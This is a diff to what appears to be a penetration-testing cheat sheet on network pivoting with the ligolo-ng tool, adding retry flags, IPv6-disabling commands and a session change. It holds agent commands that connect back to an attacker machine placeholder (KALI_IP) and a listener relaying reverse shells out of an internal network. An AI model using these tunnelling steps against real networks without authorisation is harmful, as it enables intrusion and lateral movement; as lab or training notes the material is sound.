@@ -33,16 +33,16 @@ sudo ip link set ligolo up
 ./ligolo-proxy -selfcert -laddr 0.0.0.0:11601 &
 
 # On pivot host (Linux):
-./ligolo-agent -connect KALI_IP:11601 -ignore-cert &
+./ligolo-agent -connect KALI_IP:11601 -ignore-cert -retry
 
 # On pivot host (Windows):
-.\ligolo-agent.exe -connect KALI_IP:11601 -ignore-cert
+.\ligolo-agent.exe -connect KALI_IP:11601 -ignore-cert -retry
 ```
 
-```text
+```bash
 # Ligolo console: select session and start tunnel
 ligolo >> session
-ligolo >> 0
+ligolo >> 1
 [Agent] >> ifconfig     # See internal network
 [Agent] >> start
 ```
@@ -55,7 +55,21 @@ sudo ip route add 10.10.x.0/24 dev ligolo
 nmap -sV 10.10.x.5
 ```
 
-```text
+```bash
+# Disable IPv6 address from tun0 in case
+sudo sysctl -w net.ipv6.conf.all.disable_ipv6=1
+sudo sysctl -w net.ipv6.conf.default.disable_ipv6=1
+[OR]
+sudo sysctl -w net.ipv6.conf.tun0.disable_ipv6=1
+
+# Re-enable 
+sudo sysctl -w net.ipv6.conf.all.disable_ipv6=0
+sudo sysctl -w net.ipv6.conf.default.disable_ipv6=0
+[OR]
+sudo sysctl -w net.ipv6.conf.tun0.disable_ipv6=0
+```
+
+```bash
 # Add listener for reverse shells from internal network
 [Agent] >> listener_add --addr 0.0.0.0:4444 --to 127.0.0.1:4444
 ```
